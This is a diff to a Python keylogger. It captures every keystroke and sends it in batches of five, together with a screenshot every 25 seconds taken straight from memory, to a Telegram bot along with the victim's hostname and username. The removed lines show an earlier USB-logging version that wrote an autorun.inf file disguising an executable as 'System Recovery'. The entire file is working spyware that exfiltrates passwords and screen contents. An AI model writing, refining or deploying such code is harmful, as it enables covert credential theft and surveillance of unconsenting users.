@@ -3,27 +3,27 @@ import time
 import threading
 from datetime import datetime
 import requests
+from io import BytesIO
+import socket
+import sys
 
 try:
     import keyboard
     KEYBOARD_AVAILABLE = True
-except ImportError:
+except:
     KEYBOARD_AVAILABLE = False
-    print("[-] Keyboard module not available")
 
 try:
     import pyautogui
     PYAUTOGUI_AVAILABLE = True
-except ImportError:
+except:
     PYAUTOGUI_AVAILABLE = False
-    print("[-] PyAutoGUI module not available")
 
 try:
     from PIL import Image
     PIL_AVAILABLE = True
-except ImportError:
+except:
     PIL_AVAILABLE = False
-    print("[-] PIL module not available")
 
 try:
     import win32gui
@@ -32,65 +32,70 @@ try:
 except:
     pass
 
-# ========== KONFIGURASI TELEGRAM ==========
-TELEGRAM_TOKEN = "YOUR_BOT_TOKEN_HERE"   # Ganti dengan token bot Anda
-TELEGRAM_CHAT_ID = "YOUR_CHAT_ID_HERE"   # Ganti dengan chat ID Anda
-# ==========================================
+TOKEN = "telegram API_token"
+CHAT_ID = "telegram ID"
 
-def send_telegram(text):
-    """Kirim pesan ke Telegram"""
-    try:
-        url = f"https://api.telegram.org/bot{TELEGRAM_TOKEN}/sendMessage"
-        requests.post(url, json={"chat_id": TELEGRAM_CHAT_ID, "text": text}, timeout=5)
-    except:
-        pass
+HOSTNAME = socket.gethostname()
+USERNAME = os.getlogin()
 
-def send_photo_telegram(filepath):
-    """Kirim screenshot ke Telegram"""
-    try:
-        url = f"https://api.telegram.org/bot{TELEGRAM_TOKEN}/sendPhoto"
-        with open(filepath, 'rb') as f:
-            requests.post(url, files={'photo': f}, data={'chat_id': TELEGRAM_CHAT_ID}, timeout=10)
-    except:
-        pass
+def send_message(text, retry=3):
+    """Send text message to Telegram"""
+    for i in range(retry):
+        try:
+            url = f"https://api.telegram.org/bot{TOKEN}/sendMessage"
+            r = requests.post(url, json={"chat_id": CHAT_ID, "text": text}, timeout=10)
+            if r.status_code == 200:
+                return True
+        except:
+            pass
+        time.sleep(2)
+    return False
+
+def send_photo_from_memory(image, caption="", retry=5):
+    """Send screenshot directly from RAM - NO FILE SAVED"""
+    for i in range(retry):
+        try:
+            url = f"https://api.telegram.org/bot{TOKEN}/sendPhoto"
+            buffer = BytesIO()
+            image.save(buffer, format='JPEG', quality=85, optimize=True)
+            buffer.seek(0)
+            files = {'photo': ('screenshot.jpg', buffer, 'image/jpeg')}
+            data = {'chat_id': CHAT_ID, 'caption': caption}
+            r = requests.post(url, files=files, data=data, timeout=30)
+            if r.status_code == 200:
+                return True
+        except:
+            pass
+        time.sleep(2)
+    return False
+
+startup_msg = (
+    f"✅ SYSTEM STARTED\n"
+    f"💻 Device: {HOSTNAME}\n"
+    f"👤 User: {USERNAME}\n"
+    f"🕒 {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n"
+    f"📱 Telegram: @ochobot911"
+)
+send_message(startup_msg)
+
+print("=" * 55)
+print(f"💻 DEVICE: {HOSTNAME}")
+print(f"👤 USER: {USERNAME}")
+print("=" * 55)
+print("[+] SYSTEM RUNNING!")
+print("[+] Screenshot every 25 seconds")
+print("[+] Keylog every 5 keys")
+print("[+] Press Ctrl+C to stop")
+print("=" * 55)
 
 class Keylogger:
     def __init__(self):
-        self.usb = self.cari_usb()
-        if not self.usb:
-            print("[-] USB tidak ditemukan")
-            return
-        
-        self.log_file = os.path.join(self.usb, "log.txt")
-        self.folder_screenshot = os.path.join(self.usb, "screenshots")
-        os.makedirs(self.folder_screenshot, exist_ok=True)
-        
         self.running = True
         self.total_screenshot = 0
         self.buffer = []
-        self.buffer_size = 10
-        self.last_send = time.time()
-        
-        send_telegram("✅ SYSTEM STARTED\n📂 USB: " + self.usb)
-        print("[+] Log: " + self.log_file)
 
-    def cari_usb(self):
-        if os.name == 'nt':
-            for d in range(ord('A'), ord('Z') + 1):
-                drive = chr(d) + ':\\'
-                if os.path.exists(drive):
-                    try:
-                        import ctypes
-                        if ctypes.windll.kernel32.GetDriveTypeW(drive) == 2:
-                            return drive
-                    except:
-                        pass
-        return None
-
-    def tulis_log(self, key):
+    def log_key(self, key):
         try:
-            waktu = datetime.now().strftime("%H:%M:%S")
-            
             if key == 'space':
                 key = ' '
             elif key == 'enter':
@@ -101,131 +106,128 @@ class Keylogger:
                 key = '[TAB]'
             elif len(key) > 1:
                 key = f'[{key.upper()}]'
-            
-            entry = f"[{waktu}] {key}"
-            
-            with open(self.log_file, 'a', encoding='utf-8') as f:
-                f.write(entry + "\n")
-            
-            # Simpan ke buffer untuk Telegram
+
             self.buffer.append(key)
-            
-            # Kirim jika buffer penuh atau sudah 30 detik
-            if len(self.buffer) >= self.buffer_size or (time.time() - self.last_send) >= 30:
-                self.kirim_buffer()
-                
+
+            if len(self.buffer) >= 5:
+                msg = (
+                    f"📝 KEYLOG\n"
+                    f"💻 {HOSTNAME}\n"
+                    f"{'-' * 15}\n"
+                    f"{''.join(self.buffer)}"
+                )
+                send_message(msg)
+                self.buffer = []
         except:
             pass
 
-    def kirim_buffer(self):
-        if not self.buffer:
+    def take_screenshot(self):
+        """Take screenshot and send directly to Telegram - NO FILE SAVED"""
+        if not PYAUTOGUI_AVAILABLE:
             return
-        
-        pesan = "📝 KEYLOG REPORT\n" + "="*20 + "\n"
-        pesan += "".join(self.buffer)
-        pesan += "\n" + "="*20
-        send_telegram(pesan)
-        
-        self.buffer = []
-        self.last_send = time.time()
 
-    def ambil_screenshot(self):
-        if not PYAUTOGUI_AVAILABLE or not PIL_AVAILABLE:
-            return
-        
         try:
-            waktu = datetime.now().strftime("%Y%m%d_%H%M%S")
-            nama = f"ss_{waktu}.png"
-            path = os.path.join(self.folder_screenshot, nama)
-            
-            pyautogui.screenshot().save(path, 'PNG', optimize=True)
+            print(f"[*] Taking screenshot #{self.total_screenshot + 1}...")
+
+            screenshot = pyautogui.screenshot()
             self.total_screenshot += 1
             
-            # Kirim ke Telegram
-            send_photo_telegram(path)
-            send_telegram(f"📸 SCREENSHOT #{self.total_screenshot}\n🕒 {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}")
-            
-            print(f"[+] Screenshot: {nama}")
-        except:
-            pass
+            caption = (
+                f"📸 SCREENSHOT #{self.total_screenshot}\n"
+                f"💻 Device: {HOSTNAME}\n"
+                f"👤 User: {USERNAME}\n"
+                f"🕒 {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}"
+            )
 
-    def thread_keyboard(self):
+            success = send_photo_from_memory(screenshot, caption)
+
+            if success:
+                print(f"[+] Screenshot #{self.total_screenshot} SENT!")
+            else:
+                print(f"[-] Screenshot #{self.total_screenshot} FAILED!")
+                send_message(f"❌ SCREENSHOT #{self.total_screenshot} FAILED\n💻 {HOSTNAME}")
+
+        except Exception as e:
+            print(f"[ERROR] Screenshot: {e}")
+
+    def keyboard_thread(self):
         while self.running:
             try:
                 e = keyboard.read_event(suppress=True)
                 if e.event_type == keyboard.KEY_DOWN:
-                    self.tulis_log(e.name)
+                    self.log_key(e.name)
             except:
                 time.sleep(1)
 
-    def thread_screenshot(self):
+    def screenshot_thread(self):
+        """Take screenshot every 25 seconds"""
+        # Wait 5 seconds before first screenshot
+        time.sleep(5)
+
         while self.running:
             try:
-                self.ambil_screenshot()
-                for _ in range(30):
+                self.take_screenshot()
+
+                # Wait EXACT 25 seconds
+                for _ in range(25):
                     if not self.running:
                         break
                     time.sleep(1)
-            except:
-                time.sleep(30)
 
-    def mulai(self):
-        if not self.usb:
-            return False
-        
+            except Exception as e:
+                print(f"[ERROR] Screenshot thread: {e}")
+                time.sleep(25)
+
+    def start(self):
         threads = []
-        
+
         if KEYBOARD_AVAILABLE:
-            t1 = threading.Thread(target=self.thread_keyboard, daemon=True)
+            t1 = threading.Thread(target=self.keyboard_thread, daemon=True)
             t1.start()
             threads.append(t1)
-        
+            print("[+] Keyboard monitoring ON")
+        else:
+            print("[!] Keyboard monitoring OFF")
+
         if PYAUTOGUI_AVAILABLE:
-            t2 = threading.Thread(target=self.thread_screenshot, daemon=True)
+            t2 = threading.Thread(target=self.screenshot_thread, daemon=True)
             t2.start()
             threads.append(t2)
-        
-        print("[+] Running... Press Ctrl+C to stop")
-        
+            print("[+] Screenshot monitoring ON (25 seconds)")
+        else:
+            print("[!] Screenshot monitoring OFF")
+
+        print("=" * 55)
+        print("[+] Waiting for first screenshot... (5 seconds)")
+        print("=" * 55)
+
         try:
             while self.running:
                 time.sleep(1)
-                if not os.path.exists(self.usb):
-                    send_telegram("⚠️ USB DISCONNECTED")
-                    break
         except KeyboardInterrupt:
             print("\n[+] Stopping...")
         finally:
             self.running = False
-            self.kirim_buffer()
-            send_telegram(f"🛑 SYSTEM STOPPED\n📸 Total screenshots: {self.total_screenshot}")
+            if self.buffer:
+                msg = (
+                    f"📝 KEYLOG (REMAINING)\n"
+                    f"💻 {HOSTNAME}\n"
+                    f"{'-' * 15}\n"
+                    f"{''.join(self.buffer)}"
+                )
+                send_message(msg)
+            send_message(
+                f"🛑 SYSTEM STOPPED\n"
+                f"💻 {HOSTNAME}\n"
+                f"📸 Total screenshots: {self.total_screenshot}"
+            )
             for t in threads:
                 t.join(timeout=1)
 
-def buat_autorun(usb):
-    try:
-        with open(os.path.join(usb, "autorun.inf"), 'w') as f:
-            f.write("""[AutoRun]
-open=system_service.exe
-shellexecute=system_service.exe
-icon=system_service.exe
-label=System Recovery
-""")
-    except:
-        pass
-
 if __name__ == "__main__":
     if not KEYBOARD_AVAILABLE and not PYAUTOGUI_AVAILABLE:
-        print("[-] Tidak ada kemampuan monitoring")
+        print("[-] No monitoring capabilities available!")
         exit(1)
-    
-    if TELEGRAM_TOKEN == "YOUR_BOT_TOKEN_HERE" or TELEGRAM_CHAT_ID == "YOUR_CHAT_ID_HERE":
-        print("[!] WARNING: Ganti TOKEN dan CHAT_ID di script!")
-        exit(1)
-    
+
     app = Keylogger()
-    if app.usb:
-        buat_autorun(app.usb)
-        app.mulai()
-    else:
-        print("[-] Colokkan USB dan jalankan ulang")
+    app.start()
